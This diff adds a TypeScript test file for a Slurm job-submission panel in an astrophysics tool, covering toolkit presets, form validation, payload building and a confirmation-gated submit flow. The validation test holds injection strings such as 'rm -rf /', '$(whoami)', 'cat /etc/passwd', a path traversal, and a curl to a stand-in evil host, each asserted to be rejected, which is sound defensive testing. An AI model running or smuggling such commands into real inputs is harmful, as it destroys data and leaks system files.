@@ -1,0 +1,223 @@
+import assert from 'node:assert/strict';
+import { readFileSync } from 'node:fs';
+import { resolve } from 'node:path';
+import { describe, it } from 'node:test';
+import {
+  ClusterWorkbenchPanel,
+  SLURM_TOOLKIT_PRESETS,
+  buildSbatchPreviewPayload,
+  buildSbatchSubmitPayload,
+  createDefaultSbatchDraft,
+  formatRamGb,
+  validateSbatchFormDraft,
+  type ClusterStatusResponse,
+  type JobLogsResponse,
+  type SbatchPreviewResponse,
+  type SbatchSubmitResponse,
+} from '../ClusterWorkbenchPanel';
+
+const readSrc = (rel: string) => readFileSync(resolve(process.cwd(), 'src', rel), 'utf8');
+
+describe('ClusterWorkbenchPanel (Phase A4 HPC / Slurm Orchestrator)', () => {
+  it('defines presets for all 9 heavy astrophysics toolkits and custom_python', () => {
+    const ids = SLURM_TOOLKIT_PRESETS.map((p) => p.id);
+    assert.deepEqual(ids, [
+      'yt',
+      'cloudy',
+      'rascas',
+      'powderday',
+      'prospector',
+      'voigtfit',
+      'agama',
+      'trident',
+      'custom_python',
+    ]);
+  });
+
+  it('validates sbatch form drafts and rejects shell injection and path traversal', () => {
+    const valid = createDefaultSbatchDraft('rascas');
+    assert.equal(validateSbatchFormDraft(valid), null);
+
+    assert.ok(validateSbatchFormDraft({ ...valid, partition: 'public; rm -rf /' }));
+    assert.ok(validateSbatchFormDraft({ ...valid, jobName: 'bad$(whoami)' }));
+    assert.ok(validateSbatchFormDraft({ ...valid, outputDir: '../../etc' }));
+    assert.ok(validateSbatchFormDraft({ ...valid, inputPath: 'snap | cat /etc/passwd' }));
+    assert.ok(validateSbatchFormDraft({ ...valid, walltime: '99:99:99' }));
+    assert.ok(validateSbatchFormDraft({ ...valid, cpusPerTask: 0 }));
+    assert.ok(validateSbatchFormDraft({ ...valid, memGb: 99999 }));
+
+    const custom = createDefaultSbatchDraft('custom_python');
+    assert.equal(validateSbatchFormDraft(custom), null);
+    assert.ok(validateSbatchFormDraft({ ...custom, pythonCommand: '' }));
+    assert.ok(
+      validateSbatchFormDraft({ ...custom, pythonCommand: 'run.py && curl http://evil.example' }),
+    );
+  });
+
+  it('builds preview and confirmation-gated submit payloads cleanly', () => {
+    const draft = createDefaultSbatchDraft('powderday');
+    draft.partition = 'gpu';
+    draft.gpus = 2;
+    draft.gpuType = 'a100';
+
+    const preview = buildSbatchPreviewPayload(draft);
+    assert.equal(preview.toolkit, 'powderday');
+    assert.equal(preview.partition, 'gpu');
+    assert.equal(preview.gpus, 2);
+    assert.equal(preview.gpu_type, 'a100');
+    assert.equal(preview.input_path, 'parameters_master.py');
+
+    const unconfirmed = buildSbatchSubmitPayload(draft, false);
+    assert.equal(unconfirmed.confirm, false);
+    const confirmed = buildSbatchSubmitPayload(draft, true);
+    assert.equal(confirmed.confirm, true);
+  });
+
+  it('formats host RAM values cleanly', () => {
+    assert.equal(formatRamGb(0), '0 GB');
+    assert.equal(formatRamGb(4096), '4.0 GB');
+    assert.equal(formatRamGb(512 * 1024), '512 GB');
+  });
+
+  it('enforces UI invariants: zero dot separators, zero raw title=, unified data-tooltip, no localStorage, wired into AgentDashboardModal', () => {
+    const panelCode = readSrc('components/ClusterWorkbenchPanel.ts');
+    const modalCode = readSrc('components/AgentDashboardModal.ts');
+    const codeNoComments = panelCode.replace(/\/\/.*$/gm, '');
+
+    assert.ok(!panelCode.includes('\u00b7'), 'must not contain middle dot separators');
+    assert.ok(!panelCode.includes('\u2022'), 'must not contain bullet separators');
+    assert.ok(!/\btitle=/.test(panelCode), 'must not use raw HTML title= attributes');
+    assert.ok(panelCode.includes('data-tooltip='), 'must use unified data-tooltip attributes');
+    assert.ok(!codeNoComments.includes('localStorage'), 'must not touch localStorage');
+    assert.ok(panelCode.includes('escapeHtml('), 'must escape dynamic HTML content');
+    assert.ok(modalCode.includes('ClusterWorkbenchPanel'), 'AgentDashboardModal must wire ClusterWorkbenchPanel');
+    assert.ok(modalCode.includes("id: 'cluster'"), 'AgentDashboardModal must register cluster tab');
+  });
+
+  it('handles cluster status, preview, confirmation-gated submit, and log tail via fetchImpl', async () => {
+    const calls: Array<{ url: string; method: string; body?: string }> = [];
+    const mockStatus: ClusterStatusResponse = {
+      slurm_available: true,
+      binaries: { squeue: true, sinfo: true, sacct: true, sbatch: true },
+      hostname: 'sc060',
+      cpu_cores: 16,
+      ram_total_mb: 65536,
+      ram_available_mb: 49152,
+      workspace_jobs_dir: '/tmp/slurm_jobs',
+      partitions: [
+        {
+          name: 'public',
+          availability: 'up',
+          timelimit: '7-00:00:00',
+          nodes: 60,
+          state: 'mix',
+          cpus_per_node: '128',
+          memory_mb: '515558',
+          gres: 'none',
+        },
+      ],
+      active_jobs: [],
+      warnings: [],
+    };
+    const mockPreview: SbatchPreviewResponse = {
+      toolkit: 'yt',
+      job_name: 'halosight_yt',
+      partition: 'public',
+      nodes: 1,
+      cpus_per_task: 16,
+      mem_gb: 64,
+      gpus: 0,
+      walltime: '02:00:00',
+      output_dir: '/tmp/slurm_jobs',
+      script_filename: 'halosight_yt.sbatch',
+      script: '#!/usr/bin/env bash\n#SBATCH --job-name=halosight_yt\n',
+      estimated_command: "python3 -m yt stats 'snapshot_099.hdf5'",
+      warnings: [],
+    };
+    const mockSubmit: SbatchSubmitResponse = {
+      job_id: '501234',
+      job_name: 'halosight_yt',
+      toolkit: 'yt',
+      script_path: '/tmp/slurm_jobs/halosight_yt.sbatch',
+      log_path: '/tmp/slurm_jobs/halosight-halosight_yt-501234.out',
+      err_path: '/tmp/slurm_jobs/halosight-halosight_yt-501234.err',
+      script: mockPreview.script,
+    };
+    const mockLogs: JobLogsResponse = {
+      job_id: '501234',
+      stdout_path: mockSubmit.log_path,
+      stderr_path: mockSubmit.err_path,
+      stdout: '[HaloSight] Completed job\n',
+      stderr: '',
+      stdout_truncated: false,
+      stderr_truncated: false,
+      tail_lines: 200,
+    };
+
+    const fetchImpl: typeof fetch = async (input, init) => {
+      const url = String(input);
+      const method = init?.method ?? 'GET';
+      const body = typeof init?.body === 'string' ? init.body : undefined;
+      calls.push({ url, method, body });
+      let payload: unknown = {};
+      if (url.endsWith('/api/cluster/status')) payload = mockStatus;
+      else if (url.endsWith('/api/cluster/sbatch/preview')) payload = mockPreview;
+      else if (url.endsWith('/api/cluster/sbatch/submit')) payload = mockSubmit;
+      else if (url.includes('/api/cluster/jobs/501234/logs')) payload = mockLogs;
+      return new Response(JSON.stringify(payload), {
+        status: 200,
+        headers: { 'Content-Type': 'application/json' },
+      });
+    };
+
+    let reportedJobs = -1;
+    const panel = new ClusterWorkbenchPanel({
+      apiBase: 'http://127.0.0.1:8765',
+      fetchImpl,
+      onJobCountChange: (c) => {
+        reportedJobs = c;
+      },
+    });
+
+    await panel.refreshStatus();
+    assert.equal(reportedJobs, 0);
+    assert.equal(panel.getActiveJobCount(), 0);
+    assert.equal(panel.hasCurrentPreview(), false);
+
+    // Submit without a generated preview must be blocked even if confirmChecked is set
+    const beforeNoPreview = calls.length;
+    (panel as unknown as { confirmChecked: boolean }).confirmChecked = true;
+    await panel.submitBatchJob();
+    assert.equal(calls.length, beforeNoPreview);
+
+    await panel.requestPreview();
+    assert.equal(panel.hasCurrentPreview(), true);
+    assert.ok(calls.some((c) => c.url.endsWith('/api/cluster/sbatch/preview') && c.method === 'POST'));
+
+    // Mutating the draft after preview invalidates preview and blocks submit until regenerated
+    (panel as unknown as { draft: { memGb: number } }).draft.memGb = 128;
+    assert.equal(panel.hasCurrentPreview(), false);
+    const beforeStale = calls.length;
+    (panel as unknown as { confirmChecked: boolean }).confirmChecked = true;
+    await panel.submitBatchJob();
+    assert.equal(calls.length, beforeStale);
+
+    // Regenerate preview for updated draft, verify unconfirmed submit is still blocked
+    await panel.requestPreview();
+    assert.equal(panel.hasCurrentPreview(), true);
+    const beforeBlocked = calls.length;
+    await panel.submitBatchJob();
+    assert.equal(calls.length, beforeBlocked);
+
+    // Explicit confirmation enables POST with confirm: true
+    (panel as unknown as { confirmChecked: boolean }).confirmChecked = true;
+    await panel.submitBatchJob();
+    const submitCall = calls.find((c) => c.url.endsWith('/api/cluster/sbatch/submit'));
+    assert.ok(submitCall, 'submit POST should be issued once confirmed');
+    assert.equal(JSON.parse(submitCall.body ?? '{}').confirm, true);
+
+    await panel.loadJobLogs('501234');
+    assert.ok(calls.some((c) => c.url.includes('/api/cluster/jobs/501234/logs')));
+    panel.destroy();
+  });
+});
